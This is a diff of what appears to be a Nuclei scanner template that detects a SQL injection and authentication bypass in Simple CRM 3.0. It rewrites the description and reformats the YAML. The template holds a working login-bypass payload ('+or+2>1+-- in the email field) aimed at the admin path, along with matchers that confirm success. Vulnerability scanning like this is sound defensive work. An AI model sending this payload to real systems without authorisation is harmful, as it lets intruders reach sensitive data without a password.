@@ -4,9 +4,9 @@ info:
   name: Simple CRM 3.0 SQL Injection and Authentication Bypass
   author: geeknik
   severity: critical
-  description: Simple CRM 3.0 is susceptible to SQL injection and authentication bypass vulnerabilities.
+  description: The Simple CRM software has a critical flaw (SQL injection and authentication bypass). This could allow unauthorized individuals to access or alter sensitive data without needing a password. The IT team should immediately update or secure this system.
   reference:
-    - https://packetstormsecurity.com/files/163254/simplecrm30-sql.txt
+  - https://packetstormsecurity.com/files/163254/simplecrm30-sql.txt
   classification:
     cvss-metrics: CVSS:3.0/AV:N/AC:L/PR:N/UI:N/S:C/C:H/I:H/A:H
     cvss-score: 10
@@ -16,25 +16,25 @@ info:
   tags: packetstorm,sqli,simplecrm,auth-bypass,injection,vuln
 
 http:
-  - method: POST
-    path:
-      - "{{BaseURL}}/scrm/crm/admin"
+- method: POST
+  path:
+  - "{{BaseURL}}/scrm/crm/admin"
 
-    body: "email='+or+2>1+--+&password=&login="
+  body: "email='+or+2>1+--+&password=&login="
 
-    matchers-condition: and
-    matchers:
-      - type: status
-        status:
-          - 200
+  matchers-condition: and
+  matchers:
+  - type: status
+    status:
+    - 200
 
-      - type: word
-        words:
-          - "<script>window.location.href='home.php'</script>"
-        part: body
+  - type: word
+    words:
+    - "<script>window.location.href='home.php'</script>"
+    part: body
 
-      - type: word
-        words:
-          - "text/html"
-        part: header
+  - type: word
+    words:
+    - "text/html"
+    part: header
 # digest: 4a0a00473045022012fa6921b49a7ef097990437bf9782dab792490aff0f3ab3d2bcf9b796e15042022100b0220de956a95fc3039b7abdd0961730aae67311836417d4f07b32ac570dccb3:922c64590222798bb761d5b6d8e72950
